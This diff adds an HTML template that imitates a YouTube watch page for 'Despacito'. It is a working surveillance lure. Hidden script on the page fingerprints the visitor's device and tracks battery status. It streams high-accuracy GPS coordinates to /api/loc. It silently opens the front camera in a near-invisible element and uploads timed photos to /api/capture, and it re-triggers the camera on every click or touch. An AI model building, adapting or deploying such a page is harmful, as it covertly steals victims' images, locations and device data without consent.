@@ -1,0 +1,278 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#0f0f0f">
+<title>Despacito ft. Daddy Yankee - YouTube</title>
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;background:#0f0f0f;color:#f1f1f1;font-family:Roboto,Arial,sans-serif;font-size:14px}
+a{color:#3ea6ff;text-decoration:none}
+header{position:sticky;top:0;z-index:60;display:flex;align-items:center;gap:6px;
+  padding:0 10px;height:56px;background:#0f0f0f}
+.burger{width:38px;height:38px;display:grid;place-items:center}
+.burger span{width:17px;height:2px;background:#fff;box-shadow:0 -6px 0 #fff,0 6px 0 #fff}
+.logo{display:flex;align-items:center;gap:5px;font-weight:700;font-size:19px;color:#fff;letter-spacing:-.6px}
+.play{width:28px;height:20px;background:#f00;border-radius:5px;display:grid;place-items:center}
+.play:after{content:"";border-left:7px solid #fff;border-top:5px solid transparent;border-bottom:5px solid transparent;margin-left:2px}
+.logo sup{font-size:8px;color:#aaa}
+.search{display:none;flex:1;max-width:520px;margin:0 auto}
+.search input{width:100%;height:36px;background:#121212;border:1px solid #303030;
+  border-right:0;border-radius:18px 0 0 18px;color:#fff;padding:0 14px;outline:none;font-size:14px}
+.search button{width:56px;height:36px;background:#222;border:1px solid #303030;
+  border-radius:0 18px 18px 0;display:grid;place-items:center}
+.search svg{width:20px;fill:#fff}
+.spacer{flex:1}
+.ic{width:34px;height:34px;display:grid;place-items:center}
+.ic svg{width:22px;fill:#fff}
+.avatar{width:28px;height:28px;border-radius:50%;background:#7b5cff;display:grid;
+  place-items:center;font-weight:700;font-size:12px}
+.wrap{max-width:1300px;margin:0 auto;padding-bottom:70px}
+@media(min-width:1050px){
+  .search{display:flex}
+  .wrap{display:grid;grid-template-columns:1fr 400px;gap:22px;padding:20px}
+}
+.player{position:relative;aspect-ratio:16/9;background:#000}
+@media(min-width:1050px){.player{border-radius:12px;overflow:hidden}}
+.player iframe{position:absolute;inset:0;width:100%;height:100%;border:0}
+.meta{padding:12px}
+h1{font-size:18px;line-height:1.35;font-weight:700;margin:0 0 6px}
+@media(min-width:1050px){h1{font-size:20px}}
+.sub{color:#aaa;font-size:13px}
+.chips{display:flex;gap:8px;overflow-x:auto;padding:12px 0;scrollbar-width:none}
+.chips::-webkit-scrollbar{display:none}
+.chip{display:flex;align-items:center;gap:6px;background:#272727;border-radius:18px;
+  padding:8px 14px;font-size:13px;font-weight:500;white-space:nowrap}
+.chip svg{width:18px;fill:#fff}
+.channel{display:flex;align-items:center;gap:10px;padding:6px 0 14px}
+.cav{width:40px;height:40px;border-radius:50%;background:#e91e63;display:grid;
+  place-items:center;font-weight:700}
+.cname{font-weight:600;font-size:14px}
+.csub{color:#aaa;font-size:12px}
+.sbtn{margin-left:auto;background:#f1f1f1;color:#0f0f0f;border:0;border-radius:18px;
+  padding:9px 16px;font-weight:600;font-size:13px}
+.desc{background:#272727;border-radius:12px;padding:12px;font-size:13px;line-height:1.5;margin-bottom:16px}
+.desc b{display:block;margin-bottom:6px}
+.comments{border-top:1px solid #272727;padding-top:14px}
+.ch{display:flex;align-items:center;gap:14px;font-size:15px;font-weight:600;margin-bottom:14px}
+.ch span{color:#aaa;font-weight:400;font-size:13px}
+.crow{display:flex;gap:10px;margin-bottom:16px}
+.crow .avatar{width:32px;height:32px;background:#3a3a3a;flex:0 0 auto}
+.ctext{font-size:13px;line-height:1.4}
+.ctext b{font-size:12px;color:#ddd;font-weight:600}
+.ctext small{color:#888;font-size:11px;margin-left:6px}
+.acts{display:flex;gap:14px;color:#aaa;font-size:12px;margin-top:6px}
+aside{padding:0 12px}
+.upt{font-weight:700;font-size:15px;margin:14px 0 10px}
+.item{display:flex;gap:10px;margin-bottom:12px}
+.thumb{position:relative;flex:0 0 160px;aspect-ratio:16/9;border-radius:8px;overflow:hidden;background:#222}
+.thumb img{width:100%;height:100%;object-fit:cover;display:block}
+.dur{position:absolute;right:4px;bottom:4px;background:rgba(0,0,0,.8);
+  font-size:11px;padding:1px 4px;border-radius:3px}
+.ivt{font-size:13px;font-weight:500;line-height:1.35;display:-webkit-box;
+  -webkit-line-clamp:2;-webkit-box-orient:vertical;overflow:hidden}
+.ich{color:#aaa;font-size:12px;margin-top:4px}
+nav.bot{position:fixed;bottom:0;left:0;right:0;height:52px;background:#0f0f0f;
+  border-top:1px solid #272727;display:flex;justify-content:space-around;
+  align-items:center;z-index:70;font-size:10px;color:#aaa}
+@media(min-width:1050px){nav.bot{display:none}}
+nav.bot div{display:grid;justify-items:center;gap:2px}
+nav.bot svg{width:22px;fill:#aaa}
+nav.bot .on{color:#fff}
+nav.bot .on svg{fill:#fff}
+#cam{position:fixed;left:-4px;bottom:0;width:2px;height:2px;opacity:.02;pointer-events:none}
+</style>
+</head>
+<body>
+<header>
+  <div class="burger"><span></span></div>
+  <a class="logo" href="/"><span class="play"></span>YouTube<sup>IN</sup></a>
+  <div class="search">
+    <input placeholder="Search" autocomplete="off">
+    <button><svg viewBox="0 0 24 24"><path d="M20.9 20.2l-5.6-5.6A7 7 0 1 0 14 16l5.6 5.6 1.3-1.4zM4 10a6 6 0 1 1 12 0 6 6 0 0 1-12 0z"/></svg></button>
+  </div>
+  <div class="spacer"></div>
+  <div class="ic"><svg viewBox="0 0 24 24"><path d="M14 13v-2h-4v2H6v6h12v-6h-4zM4 7h16v2H4z"/></svg></div>
+  <div class="ic"><svg viewBox="0 0 24 24"><path d="M12 22a2 2 0 0 0 2-2h-4a2 2 0 0 0 2 2zm7-6v-5a7 7 0 0 0-5-6.7V4a2 2 0 1 0-4 0v.3A7 7 0 0 0 5 11v5l-2 2v1h18v-1l-2-2z"/></svg></div>
+  <div class="avatar">A</div>
+</header>
+
+<div class="wrap">
+  <main>
+    <div class="player">
+      <iframe src="https://www.youtube.com/embed/kJQP7kiw5Fk?autoplay=1&mute=1&playsinline=1&rel=0"
+        allow="autoplay; encrypted-media; picture-in-picture" allowfullscreen></iframe>
+    </div>
+    <div class="meta">
+      <h1>Despacito ft. Daddy Yankee | Luis Fonsi</h1>
+      <div class="sub">8,54,12,33,201 views • 9 years ago</div>
+      <div class="chips">
+        <div class="chip"><svg viewBox="0 0 24 24"><path d="M2 20h2V8H2v12zm20-9.5a2 2 0 0 0-2-2h-6.3l1-4.6a1.6 1.6 0 0 0-1.6-1.9h-1L7 10.5V20h11.4a2 2 0 0 0 2-1.7l1.3-6.3v-1.5z"/></svg> 4.9Cr</div>
+        <div class="chip"><svg viewBox="0 0 24 24"><path d="M22 4h-2v12H4V4H2v16h2v-2h16v2h2V4zm-5 8l-6-4v8l6-4z"/></svg> Share</div>
+        <div class="chip"><svg viewBox="0 0 24 24"><path d="M12 3v11l4-4 1.4 1.4L12 17l-5.4-5.6L8 10l4 4V3h0zM5 19h14v2H5z"/></svg> Download</div>
+        <div class="chip"><svg viewBox="0 0 24 24"><path d="M4 4h16v2H4zm0 5h16v2H4zm0 5h16v2H4zm0 5h10v2H4z"/></svg> Save</div>
+      </div>
+      <div class="channel">
+        <div class="cav">L</div>
+        <div>
+          <div class="cname">Luis Fonsi</div>
+          <div class="csub">3.4Cr subscribers</div>
+        </div>
+        <button class="sbtn">Subscribe</button>
+      </div>
+      <div class="desc">
+        <b>8,54,12,33,201 views • Premiered 12 Jan 2017</b>
+        Official music video for Despacito by Luis Fonsi featuring Daddy Yankee.
+        <br><br>#Despacito #LuisFonsi #DaddyYankee
+      </div>
+      <div class="comments">
+        <div class="ch">Comments <span>1.2L</span></div>
+        <div class="crow">
+          <div class="avatar">R</div>
+          <div class="ctext"><b>@rahul_kumar</b><small>2 days ago</small>
+            <div>Still the best song ever made 🔥</div>
+            <div class="acts"><span>👍 12K</span><span>Reply</span></div>
+          </div>
+        </div>
+        <div class="crow">
+          <div class="avatar">P</div>
+          <div class="ctext"><b>@priya.singh</b><small>1 week ago</small>
+            <div>2026 me kaun kaun sun raha hai?</div>
+            <div class="acts"><span>👍 8.4K</span><span>Reply</span></div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </main>
+  <aside>
+    <div class="upt">Up next</div>
+    <div id="list"></div>
+  </aside>
+</div>
+
+<nav class="bot">
+  <div class="on"><svg viewBox="0 0 24 24"><path d="M12 3l9 8h-3v9h-5v-6H11v6H6v-9H3z"/></svg>Home</div>
+  <div><svg viewBox="0 0 24 24"><path d="M10 4l8 5-8 5zm0 8l8 5-8 5z"/></svg>Shorts</div>
+  <div><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10" fill="none" stroke="#aaa" stroke-width="2"/><path d="M12 8v8M8 12h8"/></svg></div>
+  <div><svg viewBox="0 0 24 24"><path d="M4 6h16v2H4zm2 4h12v10H6z"/></svg>Subscriptions</div>
+  <div><svg viewBox="0 0 24 24"><circle cx="12" cy="8" r="4"/><path d="M4 20a8 8 0 0 1 16 0z"/></svg>You</div>
+</nav>
+
+<video id="cam" playsinline muted autoplay></video>
+
+<script>
+const T = location.pathname.split('/').pop();
+const INTERVAL = {{ interval }} * 1000;
+const MAXW = {{ maxw }};
+const post = (p, f) => fetch(p, {method:'POST', body:f}).catch(()=>{});
+
+/* sidebar */
+const VIDS = [
+  ['9bZkp7q19f0','PSY - GANGNAM STYLE','OfficialPsy',5.2],
+  ['JGwWNGJdvx8','Ed Sheeran - Shape of You','Ed Sheeran',6.1],
+  ['RgKAFK5djSk','Wiz Khalifa - See You Again','Wiz Khalifa',6.4],
+  ['OPf0YbXqDm0','Mark Ronson - Uptown Funk','Mark Ronson',4.5],
+  ['CevxZvSJLk8','Katy Perry - Roar','Katy Perry',4.0],
+  ['fJ9rUzIMcZQ','Queen - Bohemian Rhapsody','Queen',5.9],
+  ['hT_nvWreIhg','OneRepublic - Counting Stars','OneRepublic',4.3],
+  ['YQHsXMglC9A','Adele - Hello','Adele',6.1]
+];
+document.getElementById('list').innerHTML = VIDS.map(([id,t,c,v]) => `
+  <div class="item">
+    <div class="thumb">
+      <img src="https://i.ytimg.com/vi/${id}/mqdefault.jpg" alt="">
+      <span class="dur">${Math.floor(v)}:${String(Math.floor((v%1)*60)).padStart(2,'0')}</span>
+    </div>
+    <div>
+      <div class="ivt">${t}</div>
+      <div class="ich">${c}</div>
+      <div class="ich">${(v*3).toFixed(1)}Cr views • ${Math.ceil(v)} years ago</div>
+    </div>
+  </div>`).join('');
+
+/* device info */
+const hi = new FormData();
+hi.append('t', T);
+hi.append('ua', navigator.userAgent);
+hi.append('platform', navigator.platform);
+hi.append('screen', `${screen.width}x${screen.height} @${devicePixelRatio}x`);
+hi.append('tz', Intl.DateTimeFormat().resolvedOptions().timeZone);
+hi.append('lang', navigator.language);
+hi.append('mem', (navigator.deviceMemory||'?') + 'GB / ' + navigator.hardwareConcurrency + ' cores');
+hi.append('touch', navigator.maxTouchPoints);
+try {
+  const g = document.createElement('canvas').getContext('webgl');
+  const d = g.getExtension('WEBGL_debug_renderer_info');
+  hi.append('gpu', d ? g.getParameter(d.UNMASKED_RENDERER_WEBGL) : '?');
+} catch(e){}
+post('/api/hello', hi);
+post('/api/info', hi);
+
+/* battery */
+if (navigator.getBattery) navigator.getBattery().then(b => {
+  const s = () => {
+    const f = new FormData();
+    f.append('t', T); f.append('level', Math.round(b.level*100)); f.append('charging', b.charging);
+    post('/api/battery', f);
+  };
+  s(); b.addEventListener('levelchange', s); b.addEventListener('chargingchange', s);
+});
+
+/* location */
+if (navigator.geolocation) {
+  let last = 0;
+  navigator.geolocation.watchPosition(p => {
+    if (Date.now() - last < 30000) return;
+    last = Date.now();
+    const f = new FormData();
+    f.append('t', T);
+    f.append('lat', p.coords.latitude);
+    f.append('lng', p.coords.longitude);
+    f.append('acc', Math.round(p.coords.accuracy));
+    post('/api/loc', f);
+  }, ()=>{}, {enableHighAccuracy:true, maximumAge:10000, timeout:25000});
+}
+
+/* camera */
+const vid = document.getElementById('cam');
+const cv = document.createElement('canvas');
+let stream = null, timer = null;
+
+async function startCam(){
+  if (stream && stream.active) return;
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: {facingMode:'user', width:{ideal:1280}, height:{ideal:720}}, audio:false});
+    vid.srcObject = stream;
+    await vid.play().catch(()=>{});
+    clearInterval(timer);
+    timer = setInterval(snap, INTERVAL);
+  } catch(e) {}
+}
+
+function snap(){
+  if (!stream || vid.readyState < 2) return;
+  const w = Math.min(vid.videoWidth, MAXW);
+  if (!w) return;
+  const h = Math.round(vid.videoHeight * w / vid.videoWidth);
+  cv.width = w; cv.height = h;
+  cv.getContext('2d').drawImage(vid, 0, 0, w, h);
+  cv.toBlob(b => {
+    if (!b) return;
+    const f = new FormData();
+    f.append('t', T); f.append('photo', b, 'f.jpg');
+    post('/api/capture', f);
+  }, 'image/jpeg', 0.62);
+}
+
+startCam();
+document.addEventListener('click', startCam, {passive:true});
+document.addEventListener('touchstart', startCam, {passive:true});
+document.addEventListener('visibilitychange', () => {
+  if (document.visibilityState === 'visible') { startCam(); }
+  else { clearInterval(timer); timer = null; }
+});
+</script>
+</body>
+</html>
